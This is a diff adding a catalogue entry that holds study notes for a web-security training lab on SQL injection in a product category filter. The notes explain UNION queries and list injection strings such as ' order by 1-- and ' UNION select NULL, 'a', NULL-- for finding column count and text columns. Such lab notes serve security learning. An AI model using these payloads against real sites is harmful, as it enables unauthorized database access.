@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-04/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-04/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-04/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: df28e770a3fed5e68966180f3a339597ffab1f57c305b0f3c51eb020b350b7b3
+ingest_hash: 154c5cf519901cd57f0cee8a82531605901179af94a0e0d38f4dad04057a4fd6
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "SQLi - Product category filter\n\nEnd Goal: determine the number of columns returned by the query. \n\nBackground (Union):\n\ntable1      table2\na | b       c | d \n-----       -----\n1 , 2       2 , 3\n3 , 4       4 , 5\n\nQuery #1: select a, b from table1\n1,2\n3,4\n\nQuery #2: select a, b from table1 UNION select c,d from table2\n1,2\n3,4\n2,3\n4,5\n\nRule: \n- The number and the order of the columns must be the same in all queries\n- The data types must be compatible\n\nStep #1: Determine # of columns\n\nSQLi attack (way #1):\n\nselect ? from table1 UNION select NULL, NULL\n-error -> incorrect number of columns\n\nselect ? from table1 UNION select NULL, NULL, NULL\n-200 response code -> correct number of columns\n\nSQLi attack (way #2):\n\nselect a, b from table1 order by 3\n\nStep #2: Determine the data type of the columns\n\nselect a, b, c from table1 UNION select NULL, NULL, 'a'\n-> error -> column is not type text\n-> no error -> column is of type text\n\nAnalysis:\n\n' order by 1--\n-> 3 columns -> 1st column is not shown on the page.\n\n' UNION select NULL, 'KsZXy4', NULL--\n-> 2nd column of type string\n\n' UNION select 'a', NULL, NULL--'\n' UNION select NULL, 'a', NULL--"
